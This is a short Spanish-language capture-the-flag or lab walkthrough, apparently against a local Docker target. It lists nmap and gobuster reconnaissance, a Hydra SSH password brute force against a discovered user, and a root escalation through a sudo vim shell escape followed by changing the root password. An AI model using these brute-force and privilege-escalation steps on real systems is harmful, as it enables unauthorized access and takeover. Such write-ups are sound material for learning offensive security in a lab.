@@ -1,0 +1,23 @@
+172.17.0.2
+
+
+1. Reconocimiento
+
+- NMAP:
+	nmap a la ip con -sC y sV
+- Gobuster:
+	
+	gobuster dir -u http://172.17.0.2 -w /usr/share/wordlists/dirb/common.txt -x php,html,js,txt
+
+	descubro el directorio http://172.17.0.2/backup/backup.txt donde se descubre el usuario russoski
+
+2. Explotacion
+
+- Hydra:
+
+	hydra -l russoski -P /usr/share/wordlists/metasploit/unix_passwords.txt ssh://172.18.0.2
+
+- Root:
+	sudo -l -> /usr/bin/vim -> sudo vim -c ':!/bin/sh' -> Obtengo root
+	con sudo -i, inicio sesion de shell como root
+	con passwd cambio la contrasenia
